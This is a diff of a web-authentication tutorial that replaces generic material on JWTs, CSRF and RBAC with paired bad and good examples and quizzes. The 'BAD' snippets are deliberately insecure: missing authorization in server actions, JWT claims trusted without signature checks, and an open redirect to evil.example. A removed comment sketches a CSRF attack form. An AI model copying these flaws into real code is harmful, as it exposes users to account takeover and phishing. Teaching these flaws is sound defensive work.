-        refreshSubscribers.forEach(callback => callback(newToken));
-        refreshSubscribers = [];
-        
-        originalRequest.headers.Authorization = `Bearer ${newToken}`;
-        return api(originalRequest);
-      } catch (refreshError) {
-        // Refresh failed, logout
-        authService.logout();
-        window.location.href = '/login';
-        throw refreshError;
-      } finally {
-        isRefreshing = false;
-      }
-    }
-    
-    return Promise.reject(error);
-  }
-);
-```
-
-**Why it matters:** Users shouldn't have to re-login every 15 minutes. Refresh tokens enable seamless token renewal.
-
-### 3. Missing CSRF Protection with Cookies
-**Mistake:** Using cookies for auth without CSRF tokens, allowing cross-site request forgery.
-
-```javascript
-// ❌ BAD: Cookie-based auth without CSRF protection
-// Server sets auth cookie
-app.post('/api/login', (req, res) => {
-  res.cookie('auth', token, { httpOnly: true });
-  res.json({ success: true });
-});
-
-// Browser automatically sends cookie with EVERY request
-// Attacker creates malicious site:
-// <form action="https://yoursite.com/api/transfer-money" method="POST">
-//   <input name="to" value="attacker" />
-//   <input name="amount" value="1000" />
-// </form>
-// <script>document.forms[0].submit()</script>
-//
-// When victim visits attacker site, form submits with victim's cookie!
-
-
-// ✅ GOOD: CSRF token verification
-// Server generates CSRF token and sends in cookie + header
-app.post('/api/login', (req, res) => {
-  const csrfToken = generateCSRFToken();
-  
-  res.cookie('auth', authToken, { httpOnly: true, sameSite: 'strict' });
-  res.cookie('csrf', csrfToken, { sameSite: 'strict' });  // Readable by JS
-  
-  res.json({ success: true, csrfToken });
-});
-
-// Client includes CSRF token in header
-axios.interceptors.request.use(config => {
-  const csrfToken = getCookie('csrf');
-  if (csrfToken) {
-    config.headers['X-CSRF-Token'] = csrfToken;
-  }
-  return config;
-});
-
-// Server verifies token matches
-app.post('/api/transfer-money', (req, res) => {
-  const csrfFromHeader = req.headers['x-csrf-token'];
-  const csrfFromCookie = req.cookies.csrf;
-  
-  if (csrfFromHeader !== csrfFromCookie) {
-    return res.status(403).json({ error: 'CSRF validation failed' });
-  }
-  
-  // Process transfer...
-});
-
-// Attacker can't get CSRF token (different origin)
-// sameSite='strict' prevents cookie from being sent cross-origin
-```
-
-**Why it matters:** CSRF attacks trick browsers into making authenticated requests to your site from malicious sites.
-
-## Token Service
-
-### JWT Authentication
-
-Token-based auth uses JWT (JSON Web Tokens) for stateless authentication, meaning the server does not need to store session data. The token contains information about the user and is signed to prevent tampering.
-
-**JWT Structure**: 
-- Header: Contains metadata about the token (algorithm and type).
-- Payload: Contains claims (e.g., user ID, roles).
-- Signature: Verifies the integrity of the token.
-
-### Token Expiration
-- **Access Token**: Typically has a short lifespan (e.g., 1 hour).
-- **Refresh Token**: Longer lifespan (e.g., 30 days) and is used to obtain a new access token once it expires.
-
-### Example of Token Generation:
-```json
-{
-  "user_id": 123456,
-  "email": "user@example.com",
-  "roles": ["user", "admin"],
-  "iat": 1627905189,
-  "exp": 1627908789
+export async function DELETE(request, { params }) {
+  const user = await currentUser();
+  if (!user) return new Response(null, { status: 401 });
+  await projects.remove((await params).id);
+  return new Response(null, { status: 204 });
 }
 ```
 
----
+```jsx
+// ✅ GOOD: the GET handler sends the answer for this record
+return Response.json({ ...project, can: { delete: can(user, "delete", project) } });
 
-## Roles and Permissions
+// The component shows that answer, and DELETE asks can() again
+{project.can.delete && <Button onClick={() => removeProject(project.id)}>Delete</Button>}
+```
 
-Most SPA backends support Role-Based Access Control (RBAC). Roles are assigned to users, and these roles determine what actions they can perform within the application.
+**Why it matters:** Broken access control is number one in the OWASP Top 10 for 2025, and this is its everyday form. The bad version passes every click-through, because the person clicking is an admin.
 
-### Role Definitions:
-- **Admin**: Full access to all resources and configuration settings.
-- **User**: Limited access to resources and personal data.
-- **Guest**: Can view publicly available content only.
+### 2. One check at the front door
+**Mistake:** Relying on `proxy.js` (`middleware.js` before Next.js 16) for the whole admin area.
 
-### Permission Checks:
-Each API request that requires authorization must include a valid JWT or session token. Based on the user's role, the system will grant or deny access to specific resources.
+```js
+// ❌ BAD: the page is covered, the action is a separate way in
+// proxy.js
+export function proxy(request) {
+  if (!request.cookies.has("session")) {
+    return NextResponse.redirect(new URL("/login", request.url));
+  }
+}
+export const config = { matcher: "/admin/:path*" };
 
-Example:
-- **Admin** can view and modify user data, while **User** can only access their own data.
+// app/actions.js ("use server")
+export async function removeUser(id) {
+  await users.remove(id);
+}
+```
 
----
+```js
+// ✅ GOOD: the action checks its own caller, with a removeUser rule in permissions.js
+export async function removeUser(id) {
+  const user = await currentUser();
+  const target = await users.find(id);
+  if (!user || !target || !can(user, "removeUser", target)) throw new Error("Not allowed");
+  await users.remove(id);
+}
+```
 
-## Session Management
+**Why it matters:** An exported server action answers a direct `POST`. Import it on a page outside `/admin` and the matcher no longer covers it. The check above is also satisfied by any cookie called `session`. And in March 2025 Vercel patched a flaw that let one request header skip this layer on self-hosted Next.js applications.
 
-- **Create Session**: Upon successful login, a session is created.
-- **Session Expiration**: The session may expire after a set time or if the user logs out.
-- **Session Termination**: Sessions can be manually terminated via an API endpoint.
+### 3. Decoding a token and calling it verified
+**Mistake:** Reading the claims, checking the date, and trusting the rest.
 
----
+```js
+// ❌ BAD: anyone can type this payload
+const claims = JSON.parse(atob(token.split(".")[1]));
+if (claims.exp * 1000 > Date.now()) {
+  request.user = { id: claims.sub, role: claims.role };
+}
+```
 
-## Multi-factor Authentication (MFA) (Optional)
+```js
+// ✅ GOOD: signature first, then who issued it and for whom (jose 6)
+import { createRemoteJWKSet, jwtVerify } from "jose";
 
-If enabled, users will be prompted for an additional form of authentication, such as a one-time passcode (OTP) sent via email or SMS, after entering their primary credentials.
+const keys = createRemoteJWKSet(new URL(process.env.OIDC_JWKS_URI));
 
----
+const { payload } = await jwtVerify(token, keys, {
+  issuer: process.env.OIDC_ISSUER,
+  audience: "https://api.example.com",
+  algorithms: ["RS256"],
+  requiredClaims: ["sub", "exp"],
+});
+```
 
-## API Endpoints
+**Why it matters:** The payload of a JWT is base64, not encryption and not proof. Hand the first version a token with the role `admin` and the word `anything` as its signature, and it lets you in. Decoding is fine for showing a name. It must never decide anything.
 
-| Endpoint                          | Method | Description                                            |
-|-----------------------------------|--------|--------------------------------------------------------|
-| `/auth/login`                     | POST   | Login and obtain access token                         |
-| `/auth/register`                  | POST   | Register a new user                                   |
-| `/auth/forgot-password`           | POST   | Request password reset                                |
-| `/auth/reset-password`            | POST   | Reset password using a token                          |
-| `/auth/refresh-token`             | POST   | Obtain a new access token using refresh token         |
-| `/auth/logout`                    | POST   | Log out (terminate session)                           |
+### 4. Following `returnTo` wherever it points
+**Mistake:** Sending the user "back" to an address taken from the URL.
 
----
+```js
+// ❌ BAD: /login?returnTo=https://evil.example starts on your domain
+window.location.assign(params.get("returnTo") || "/");
+```
 
-## Error Handling
+```js
+// ✅ GOOD: same origin, or home
+export function safeReturnTo(value, origin = window.location.origin) {
+  const home = new URL("/", origin);
+  if (!value || !URL.canParse(value, origin)) return home.href;
+  const target = new URL(value, origin);
+  return target.origin === home.origin ? target.href : home.href;
+}
+```
 
-- **400 Bad Request**: Input validation failed.
-- **401 Unauthorized**: Authentication required or failed.
-- **403 Forbidden**: Insufficient permissions.
-- **404 Not Found**: Resource not found (e.g., user).
-- **500 Internal Server Error**: An unexpected error occurred.
-
----
-
-## Security Considerations
-
-- **Password Storage**: Ensure passwords are hashed using a secure algorithm (e.g., bcrypt or Argon2).
-- **Token Storage**: Tokens should be securely stored, ideally in HTTP-only cookies.
-- **Rate Limiting**: Implement rate limiting to prevent brute-force attacks.
+**Why it matters:** The link looks like yours, the sign-in is real, and the next page asks for the password "again". Testing for a leading `/` is not enough: the browser reads `//evil.example` and `/\evil.example` as other sites. Parse the address and compare origins.
 
 ## Quick Quiz
 
 {% include quiz.html id="authentication-1"
-   question="Where should a JWT access token be stored on the client?"
-   options="A|Hardcoded in a data attribute;;B|In memory (variable or short-lived cache) with a rotating refresh token in an httpOnly, Secure, SameSite cookie — localStorage is readable by any XSS-injected script, which is a critical token exfiltration vector;;C|In the URL hash;;D|localStorage with a long expiry"
-   correct="B"
-   explanation="Memory + httpOnly refresh cookie is the defence-in-depth default. A stored access token is as good as compromised the moment XSS lands." %}
+   question="A generated change hides &quot;Delete project&quot; from everyone but the owner. What do you check first?"
+   options="A|That the button is also gone from the keyboard tab order;;B|That the route guard redirects people who are signed out;;C|What the endpoint answers when another signed-in user calls it;;D|That the user's role is read from the store and not passed down through props"
+   correct="C"
+   explanation="The button is a courtesy. The endpoint decides, and it has to look at this user and this project. A, B and D all concern what is shown." %}
 
 {% include quiz.html id="authentication-2"
-   question="How do you implement silent token refresh without logging users out mid-session?"
-   options="A|When the API returns 401, an interceptor pauses in-flight requests, calls the refresh endpoint (using a refresh token in an httpOnly cookie), swaps in the new access token, and retries the queued requests — transparent to the UI;;B|Never expire tokens;;C|Poll the refresh endpoint every second;;D|Ask the user to re-log in whenever the token expires"
-   correct="A"
-   explanation="Coalescing in-flight requests during refresh avoids stampedes, and the httpOnly refresh cookie means JS never touches the long-lived secret." %}
+   question="Your page decodes a JWT and finds <code>role: admin</code> and an expiry next week. What do you know?"
+   options="A|That the user is an admin until next week;;B|Only what the token says about itself;;C|That the provider issued it, since the claims are readable"
+   correct="B"
+   explanation="Anyone can write a payload. Only a verified signature, from the right issuer and for your audience, turns a claim into a fact." %}
 
 {% include quiz.html id="authentication-3"
-   question="What's the cleanest way to protect routes in a React app?"
-   options="A|Use window.location everywhere;;B|Redirect in useEffect on every page;;C|Check auth in every page component individually;;D|Wrap protected routes in a ProtectedRoute / RequireAuth component (or a layout route) that reads auth state and redirects to /login when unauthenticated, preserving the intended destination so the user lands back there after signing in"
-   correct="D"
-   explanation="A route-level guard keeps auth logic in one spot, handles return-to-URL cleanly, and composes with role-based guards for authorization." %}
+   question="You ask an agent to add sign-in to <code>chota-react-saga</code>. Which sentence changes the result most?"
+   options="A|<code>src/utils/api.js</code> is a mock in the browser, so the check needs a real server;;B|Follow the folder structure and naming of the todo feature, including its sagas and tests;;C|Use JWTs with a short-lived access token and a refresh token that rotates;;D|Make sure that the login page is accessible and works in dark mode"
+   correct="A"
+   explanation="Without that fact, the shortest working answer compares a password inside the mock. B gives you tidy files around a check that protects nothing." %}
 
 {% include quiz.html id="authentication-4"
-   question="What is the difference between authentication and authorization?"
-   options="A|Authorization happens first;;B|They are synonyms;;C|Authorization is a UI concern only;;D|Authentication answers &quot;who are you?&quot; (login, MFA, SSO); authorization answers &quot;what are you allowed to do?&quot; (roles, permissions, ACLs). You need the first before you can meaningfully enforce the second"
+   question="Someone signs in with a second provider that reports an email you already have on file. What identifies the account?"
+   options="A|The email address, since it is unique in your table;;B|The email, if the provider marks it as verified;;C|The access token;;D|The issuer together with the subject"
    correct="D"
-   explanation="AuthN proves identity; AuthZ enforces policy. Many security bugs come from conflating the two or from checking only one at the wrong layer." %}
+   explanation="OpenID Connect promises that only <code>iss</code> and <code>sub</code> together are unique and stable. Link a second provider only after the person has signed in to the first account." %}
 
 {% include quiz.html id="authentication-5"
-   question="Which of these is NOT a standard production hardening for auth?"
-   options="A|Short-lived access tokens with rotating refresh tokens;;B|HTTPS everywhere and Secure+SameSite+httpOnly cookies;;C|Rate-limiting login and refresh endpoints, plus MFA for sensitive actions;;D|Logging plaintext passwords in audit trails so you can debug"
-   correct="D"
-   explanation="Never log plaintext credentials — it turns every log aggregator into a secondary credentials breach risk. A/B/C are the usual defence-in-depth stack." %}
+   question="An agent needs an example request to debug a <code>401</code>. What do you give it?"
+   options="A|&quot;Copy as cURL&quot; from DevTools, so that nothing is missing;;B|The method, path and header names, with the cookie and token values replaced;;C|Your <code>.env</code> file, so that it can sign in for itself"
+   correct="B"
+   explanation="A copied request carries your live session. The shape of the request is what helps with the diagnosis. The secret inside it does not." %}
 
 ## References
-- https://zivukushingai.medium.com/everything-you-need-to-know-about-frontend-and-backend-authentication-ultimate-guide-7142a752249c
-- https://webauthn.guide/
+
+- [RFC 10017: OAuth 2.0 for Browser-Based Applications](https://www.rfc-editor.org/rfc/rfc10017.html), IETF, August 2026: which architecture to choose, in order of security
+- [RFC 9700: Best Current Practice for OAuth 2.0 Security](https://www.rfc-editor.org/rfc/rfc9700.html), IETF, January 2025: why PKCE, and which grants to stop using
+- [A01:2025 Broken Access Control](https://top10.owasp.org/2025/A01_2025-Broken_Access_Control/), OWASP Top 10
+- [SP 800-63B-4: Authentication](https://pages.nist.gov/800-63-4/sp800-63b.html), NIST, August 2025: the password rules quoted above
+- [Passkeys](https://developer.mozilla.org/en-US/docs/Web/Security/Authentication/Passkeys), MDN, updated September 2026
+- [Postmortem on Next.js Middleware bypass](https://vercel.com/blog/postmortem-on-next-js-middleware-bypass), Vercel, March 2025
+- [Data Security](https://nextjs.org/docs/app/guides/data-security), Next.js documentation: checks inside server actions
+- [Session](session.html): what happens after sign-in, from cookie flags to signing out
